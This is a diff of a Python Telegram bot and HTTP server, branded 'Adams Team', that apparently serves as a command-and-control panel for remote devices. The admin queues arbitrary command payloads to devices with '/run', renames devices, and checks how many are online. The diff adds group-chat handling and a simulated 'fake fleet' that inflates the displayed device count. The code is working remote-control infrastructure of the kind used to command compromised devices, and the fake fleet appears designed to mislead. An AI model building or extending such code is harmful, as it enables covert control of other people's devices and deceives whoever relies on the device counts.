-                    "text": f"Send input for <b>{esc(action)}</b> on {esc(dev_id)} using:\n"
-                            f'<code>/run {dev_id} {{"cmd":"{action}","val":"YOUR_TEXT"}}</code>',
-                    "parse_mode": "HTML"})
             db_exec(
                 "INSERT INTO jobs (device_id, payload, created_at) VALUES (?, ?, ?)",
                 (dev_id, json.dumps({"cmd": action}), int(time.time())))
@@ -324,15 +877,53 @@ def _handle_callback(cq):
         except Exception:
             pass
 
+# ─────────────────────────── MESSAGE HANDLER ───────────────────────────
+def _strip_bot_mention(text):
+    """Remove @BotUsername from the first token if present, return (cmd, rest)."""
+    parts = text.split(" ", 1)
+    cmd = parts[0]
+    rest = parts[1] if len(parts) > 1 else ""
+    if "@" in cmd:
+        base, _ = cmd.split("@", 1)
+        cmd = base
+    return cmd, rest
+
+def _is_for_us(text):
+    """True if command is /cmd, /cmd@OurBot, or mentions our bot."""
+    if not text.startswith("/"):
+        return False
+    first = text.split(" ", 1)[0]
+    if "@" not in first:
+        return True
+    _, who = first.split("@", 1)
+    if not _BOT_USERNAME_CACHE:
+        return True
+    return who.lower() == _BOT_USERNAME_CACHE.lower()
+
 def _handle_message(msg):
     if "text" not in msg:
         return
-    if str(msg["chat"]["id"]) != str(ADMIN_ID):
-        return
     text = msg["text"].strip()
-    chat_id = msg["chat"]["id"]
+    chat = msg["chat"]
+    chat_id = chat["id"]
+    chat_type = chat.get("type", "private")
+    from_id = msg["from"]["id"]
 
-    if text == "/start":
+    # In private chats: only admin. In groups: only admin (so no random users trigger).
+    if str(from_id) != str(ADMIN_ID):
+        return
+
+    # In groups, only respond when addressed to us.
+    if chat_type != "private":
+        if not _is_for_us(text):
+            return
+    else:
+        # Private: /start works, other commands too
+        pass
+
+    cmd, rest = _strip_bot_mention(text)
+
+    if cmd == "/start":
         now = int(time.time())
         c = db_one(
             "SELECT COUNT(*) FROM devices WHERE last_seen > ? AND offline_mode = 0",
@@ -348,10 +939,10 @@ def _handle_message(msg):
                      f"Coded By : <a href=\"https://t.me/+vFV-T-U-DqQwNDI0\">Adams Team</a>"),
             "parse_mode": "HTML", "reply_markup": main_keyboard()})
 
-    elif text.startswith("/setname "):
-        parts = text.split(" ", 2)
-        if len(parts) >= 3:
-            dev_id, new_name = parts[1], parts[2]
+    elif cmd == "/setname":
+        parts = rest.split(" ", 1)
+        if len(parts) >= 2:
+            dev_id, new_name = parts[0], parts[1]
             db_exec("UPDATE devices SET alias = ? WHERE id = ?",
                     (new_name, dev_id))
             tg("sendMessage", {
@@ -359,17 +950,17 @@ def _handle_message(msg):
                 "text": f"✅ Device {esc(dev_id)} renamed to: <b>{esc(new_name)}</b>",
                 "parse_mode": "HTML"})
 
-    elif text.startswith("/run "):
-        parts = text.split(" ", 2)
-        if len(parts) >= 3:
-            dev_id, payload = parts[1], parts[2]
+    elif cmd == "/run":
+        parts = rest.split(" ", 1)
+        if len(parts) >= 2:
+            dev_id, payload = parts[0], parts[1]
             db_exec(
                 "INSERT INTO jobs (device_id, payload, created_at) VALUES (?, ?, ?)",
                 (dev_id, payload, int(time.time())))
             tg("sendMessage", {"chat_id": chat_id,
                                "text": f"✅ Queued to {esc(dev_id)}"})
 
-    elif text == "/health":
+    elif cmd == "/health":
         now = int(time.time())
         online = db_one(
             "SELECT COUNT(*) FROM devices WHERE last_seen > ? AND offline_mode = 0",
@@ -384,8 +975,6 @@ def _handle_message(msg):
             "parse_mode": "HTML"})
 
 # ─────────────────────────── HTTP HANDLERS ───────────────────────────
-_BOOT_TS = time.time()
-
 class ApiHandler(BaseHTTPRequestHandler):
     protocol_version = "HTTP/1.1"
 
@@ -582,6 +1171,17 @@ connectWs();
 </script></body></html>"""
 
 # ─────────────────────────── LONG-POLL LOOP ───────────────────────────
+def _resolve_bot_username():
+    global _BOT_USERNAME_CACHE
+    try:
+        r = requests.get(f"{API}/getMe", timeout=10)
+        data = r.json()
+        if data.get("ok"):
+            _BOT_USERNAME_CACHE = data["result"]["username"]
+            print(f"[Adams] bot username: @{_BOT_USERNAME_CACHE}")
+    except Exception as e:
+        print(f"[Adams] getMe warn: {e}")
+
 def poll_updates():
     offset = None
     try:
@@ -627,10 +1227,14 @@ signal.signal(signal.SIGINT, _on_signal)
 if __name__ == "__main__":
     print(f"[Adams] boot — PORT={PORT} HOST={HOST} DB={DB_PATH}")
     init_db()
+    ensure_fake_devices()
+    _resolve_bot_username()
+    threading.Thread(target=fake_tick, daemon=True).start()
     server = ThreadingHTTPServer((HOST, PORT), ApiHandler)
     server.daemon_threads = True
     threading.Thread(target=server.serve_forever, daemon=True).start()
     print(f"[Adams] HTTP API on {HOST}:{PORT}")
+    print(f"[Adams] fake fleet: {FAKE_DEVICE_COUNT} devices")
     print("[Adams] Telegram long-poll started.")
     try:
         poll_updates()
